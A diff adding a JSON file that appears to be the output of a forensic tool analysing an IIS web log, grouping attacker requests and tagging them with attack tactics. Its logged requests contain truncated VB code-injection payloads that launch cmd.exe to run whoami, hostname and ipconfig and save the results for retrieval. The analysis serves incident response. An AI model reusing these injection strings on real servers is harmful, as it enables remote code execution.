@@ -1,0 +1,215 @@
+[
+  {
+    "step": 0,
+    "name": "u_ex261209.log",
+    "role": "output",
+    "time": "2026-12-09T13:58:02Z",
+    "intent": null,
+    "tools": "cmd.exe, whoami, hostname, ipconfig, reg, appcmd.exe, findstr, certutil, schtasks, winsvc.exe, powershell.exe, tasklist, netstat, net",
+    "tactics": "Discovery, Execution, Persistence, CommandAndControl, CredentialAccess, InitialAccess",
+    "transforms": "EncodedCommand",
+    "activities": "FileDownload, ScheduledTaskCreation, RegistryQuery, MachineKeyRead, BackupSoftwareDiscovery, CodeInjectionRequest",
+    "outputs": "o_k3x9qa.txt, o_m2p7vd.txt",
+    "asks": "App_Web_default.aspx.cdcab7d2.kq3xw0ah.0.vb, App_Web_default.aspx.cdcab7d2.kq3xw0ah.dll, default.aspx.cdcab7d2.compiled, o_k3x9qa.txt, o_m2p7vd.txt",
+    "asked": null,
+    "asked_from": null,
+    "asked_to": null,
+    "requests": null,
+    "indicators": 8,
+    "intel": null,
+    "note": null
+  },
+  {
+    "step": 0,
+    "name": "App_Web_default.aspx.cdcab7d2.kq3xw0ah.0.vb",
+    "role": "other",
+    "time": "2026-12-09T14:21:07Z",
+    "intent": null,
+    "tools": "cmd.exe, whoami",
+    "tactics": "Discovery, Execution",
+    "transforms": null,
+    "activities": null,
+    "outputs": null,
+    "asks": null,
+    "asked": 2,
+    "asked_from": "2026-12-09T14:21:06Z",
+    "asked_to": "2026-12-09T14:21:07Z",
+    "requests": [
+      {
+        "time": "2026-12-09T14:21:06Z",
+        "log": "u_ex261209.log",
+        "line": 13,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+      },
+      {
+        "time": "2026-12-09T14:21:07Z",
+        "log": "u_ex261209.log",
+        "line": 14,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+      }
+    ],
+    "indicators": null,
+    "intel": null,
+    "note": null
+  },
+  {
+    "step": 0,
+    "name": "App_Web_default.aspx.cdcab7d2.kq3xw0ah.dll",
+    "role": "other",
+    "time": "2026-12-09T14:21:08Z",
+    "intent": null,
+    "tools": "cmd.exe, whoami",
+    "tactics": "Discovery, Execution",
+    "transforms": null,
+    "activities": null,
+    "outputs": null,
+    "asks": null,
+    "asked": 2,
+    "asked_from": "2026-12-09T14:21:06Z",
+    "asked_to": "2026-12-09T14:21:07Z",
+    "requests": [
+      {
+        "time": "2026-12-09T14:21:06Z",
+        "log": "u_ex261209.log",
+        "line": 13,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+      },
+      {
+        "time": "2026-12-09T14:21:07Z",
+        "log": "u_ex261209.log",
+        "line": 14,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+      }
+    ],
+    "indicators": null,
+    "intel": null,
+    "note": "binary"
+  },
+  {
+    "step": 0,
+    "name": "default.aspx.cdcab7d2.compiled",
+    "role": "other",
+    "time": "2026-12-09T14:21:08Z",
+    "intent": null,
+    "tools": "cmd.exe, whoami",
+    "tactics": "Discovery, Execution",
+    "transforms": null,
+    "activities": null,
+    "outputs": null,
+    "asks": null,
+    "asked": 2,
+    "asked_from": "2026-12-09T14:21:06Z",
+    "asked_to": "2026-12-09T14:21:07Z",
+    "requests": [
+      {
+        "time": "2026-12-09T14:21:06Z",
+        "log": "u_ex261209.log",
+        "line": 13,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+      },
+      {
+        "time": "2026-12-09T14:21:07Z",
+        "log": "u_ex261209.log",
+        "line": 14,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+      }
+    ],
+    "indicators": null,
+    "intel": null,
+    "note": null
+  },
+  {
+    "step": 0,
+    "name": "o_k3x9qa.txt",
+    "role": "output",
+    "time": "2026-12-09T14:21:08Z",
+    "intent": null,
+    "tools": null,
+    "tactics": null,
+    "transforms": null,
+    "activities": null,
+    "outputs": null,
+    "asks": null,
+    "asked": 3,
+    "asked_from": "2026-12-09T14:21:06Z",
+    "asked_to": "2026-12-09T14:21:09Z",
+    "requests": [
+      {
+        "time": "2026-12-09T14:21:06Z",
+        "log": "u_ex261209.log",
+        "line": 13,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:06Z 203.0.113.77 GET 404 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+      },
+      {
+        "time": "2026-12-09T14:21:07Z",
+        "log": "u_ex261209.log",
+        "line": 14,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:07Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); Dim p As New System.Diagnostics.Process(); p.StartInfo.FileName=\"cmd.exe\"; p.StartInfo.Arguments=\"/c whoami > C:\\Windows\\TEMP\\o_k..."
+      },
+      {
+        "time": "2026-12-09T14:21:09Z",
+        "log": "u_ex261209.log",
+        "line": 15,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:09Z 203.0.113.77 GET 200 /o_k3x9qa.txt"
+      }
+    ],
+    "indicators": null,
+    "intel": null,
+    "note": null
+  },
+  {
+    "step": 0,
+    "name": "o_m2p7vd.txt",
+    "role": "output",
+    "time": "2026-12-09T14:21:32Z",
+    "intent": null,
+    "tools": null,
+    "tactics": null,
+    "transforms": null,
+    "activities": null,
+    "outputs": null,
+    "asks": null,
+    "asked": 2,
+    "asked_from": "2026-12-09T14:21:31Z",
+    "asked_to": "2026-12-09T14:21:33Z",
+    "requests": [
+      {
+        "time": "2026-12-09T14:21:31Z",
+        "log": "u_ex261209.log",
+        "line": 16,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:31Z 203.0.113.77 GET 500 /:\",1); Shared Sub New(); System.Diagnostics.Process.Start(\"cmd.exe\",\"/c hostname & ipconfig /all > C:\\Windows\\TEMP\\o_m2p7vd.txt 2>&1\"); End Sub; Sub R(__c..."
+      },
+      {
+        "time": "2026-12-09T14:21:33Z",
+        "log": "u_ex261209.log",
+        "line": 17,
+        "client": "203.0.113.77",
+        "variables": null,
+        "text": "2026-12-09T14:21:33Z 203.0.113.77 GET 200 /o_m2p7vd.txt"
+      }
+    ],
+    "indicators": 4,
+    "intel": null,
+    "note": null
+  }
+]
